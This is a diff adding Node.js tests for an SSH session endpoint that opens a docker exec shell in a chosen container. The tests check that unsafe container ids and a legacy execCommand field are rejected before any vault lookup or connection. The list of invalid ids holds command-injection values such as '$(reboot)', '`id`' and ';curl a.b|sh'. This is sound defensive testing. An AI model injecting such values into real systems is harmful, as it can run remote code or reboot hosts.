@@ -194,3 +194,63 @@ test("the same credential, or the session id itself, still reattaches", async (t
   assert.equal(byId.body.reattach, true);
   assert.equal(byId.body.sessionId, direct.body.sessionId);
 });
+
+test("SSH session rejects invalid container ids before vault lookup or SSH", async (t) => {
+  let vaultLookups = 0;
+  const harness = setup({ lookupVaultPassword: async () => { vaultLookups++; return "secret"; } });
+  t.after(() => fs.rmSync(harness.serverDir, { recursive: true, force: true }));
+  const invalidIds = [
+    "$(reboot)", "`id`", ";curl a.b|sh", "abc", "abcdef123456\nid", "abcdef123456 ",
+    "a".repeat(65), "", null, [], 123,
+  ];
+  for (const containerId of invalidIds) {
+    const result = await harness.invoke("POST", "/api/ssh/session", {
+      ip: "10.0.0.4", vaultItemId: "vault-1", containerId,
+    });
+    assert.equal(result.status, 400, `expected ${JSON.stringify(containerId)} to be rejected`);
+    assert.equal(result.body.detail, "containerId is invalid.");
+  }
+  assert.equal(harness.clients.length, 0);
+  assert.equal(vaultLookups, 0);
+});
+
+test("SSH session rejects the legacy execCommand field before creating a client", async (t) => {
+  let vaultLookups = 0;
+  const harness = setup({ lookupVaultPassword: async () => { vaultLookups++; return "secret"; } });
+  t.after(() => fs.rmSync(harness.serverDir, { recursive: true, force: true }));
+  const result = await harness.invoke("POST", "/api/ssh/session", {
+    ip: "10.0.0.4", vaultItemId: "vault-1", execCommand: "echo unsafe",
+  });
+  assert.equal(result.status, 400);
+  assert.equal(result.body.detail, "execCommand is no longer accepted; send containerId instead.");
+  assert.equal(harness.clients.length, 0);
+  assert.equal(vaultLookups, 0);
+});
+
+test("SSH session builds the expected docker command for valid container ids", async (t) => {
+  t.mock.timers.enable({ apis: ["setTimeout"] });
+  for (const containerId of ["abcdef123456", "a".repeat(64)]) {
+    const harness = setup();
+    t.after(() => fs.rmSync(harness.serverDir, { recursive: true, force: true }));
+    const result = await harness.invoke("POST", "/api/ssh/session", {
+      ip: "10.0.0.4", password: "secret", containerId,
+    });
+    await new Promise(resolve => setImmediate(resolve));
+    assert.equal(result.status, 200);
+    assert.equal(harness.clients.length, 1);
+    t.mock.timers.tick(1000);
+    assert.equal(harness.clients[0].stream.written,
+      `docker exec -it ${containerId} sh 2>/dev/null || docker exec -it ${containerId} bash\n`);
+  }
+});
+
+test("SSH session without a container id writes nothing to the shell", async (t) => {
+  t.mock.timers.enable({ apis: ["setTimeout"] });
+  const harness = setup();
+  t.after(() => fs.rmSync(harness.serverDir, { recursive: true, force: true }));
+  const result = await harness.invoke("POST", "/api/ssh/session", { ip: "10.0.0.4", password: "secret" });
+  await new Promise(resolve => setImmediate(resolve));
+  assert.equal(result.status, 200);
+  t.mock.timers.tick(1000);
+  assert.equal(harness.clients[0].stream.written || "", "");
+});
